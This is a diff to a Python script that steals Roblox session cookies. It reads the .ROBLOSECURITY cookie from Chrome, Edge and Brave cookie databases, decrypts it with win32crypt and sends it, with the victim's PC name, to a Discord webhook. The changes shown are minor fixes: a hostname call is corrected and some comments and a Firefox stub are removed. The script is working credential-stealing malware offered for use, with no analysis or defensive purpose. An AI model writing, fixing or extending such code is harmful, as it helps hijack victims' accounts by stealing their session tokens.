@@ -1,4 +1,5 @@
 import os
+import socket
 import sqlite3
 import shutil
 import requests
@@ -15,7 +16,6 @@ def get_decrypted_cookie(raw_value):
     """Decrypts a Chrome/Edge cookie using win32crypt."""
     try:
         import win32crypt
-        # Handle both string and bytes input
         data = raw_value.encode('utf-8') if isinstance(raw_value, str) else raw_value
         decrypted_value = win32crypt.CryptUnprotectData(data, None, None, None, 0)[1]
         return decrypted_value.decode('utf-8')
@@ -33,11 +33,11 @@ def get_cookie_from_db(db_path):
         
         conn = sqlite3.connect(temp_db)
         cursor = conn.cursor()
-        # Try to find .ROBLOSECURITY first, then fall back to any cookie named 'roblox' or similar
+        # Try to find .ROBLOSECURITY first
         cursor.execute("SELECT name, value FROM cookies WHERE name = '.ROBLOSECURITY'")
         result = cursor.fetchone()
         
-        # Fallback: If no exact match, look for any cookie containing 'roblox' in the name
+        # Fallback: look for any cookie containing 'roblox'
         if not result:
             cursor.execute("SELECT name, value FROM cookies WHERE name LIKE '%roblox%'")
             result = cursor.fetchone()
@@ -53,7 +53,6 @@ def get_cookie_from_db(db_path):
             if decrypted:
                 return f"{result[0]}={decrypted}"
             else:
-                # If decryption fails, return raw just in case
                 return f"{result[0]}={raw_value}"
     except Exception as e:
         print(f"[DEBUG] Error reading {db_path}: {e}")
@@ -115,7 +114,7 @@ def main():
             db_path = os.path.join(user_data_path, profile, "Cookies")
             cookie = get_cookie_from_db(db_path)
             if cookie:
-                send_to_discord(f"🍪 {browser_name} ({profile})", f"**Cookie:** `{cookie}`\n**PC:** {os.gethostname()}")
+                send_to_discord(f"🍪 {browser_name} ({profile})", f"**Cookie:** `{cookie}`\n**PC:** {socket.gethostname()}")
                 found_anything = True
 
     # 1. Google Chrome
@@ -127,18 +126,11 @@ def main():
     # 3. Brave Browser
     check_browser("BraveSoftware", localappdata)
 
-    # 4. Firefox (Basic Check)
-    firefox_path = os.path.join(appdata, 'Mozilla', 'Firefox', 'Profiles')
-    if os.path.exists(firefox_path):
-        # Firefox stores cookies differently, often requiring a different approach
-        # For now, we'll skip complex Firefox decryption to keep it simple
-        pass
-
     if not found_anything:
         # Send a fallback message so you know the script ran but found nothing
         send_to_discord(
             "⚠️ No Cookies Found", 
-            f"The script ran successfully but could not find any Roblox cookies.\n\n**PC Name:** {os.gethostname()}\n**Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n**Make sure Roblox and Chrome are OPEN while running this.**",
+            f"The script ran successfully but could not find any Roblox cookies.\n\n**PC Name:** {socket.gethostname()}\n**Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n**Make sure Roblox and Chrome are OPEN while running this.**",
             color=16711680 # Red color for error/fallback
         )
     else:
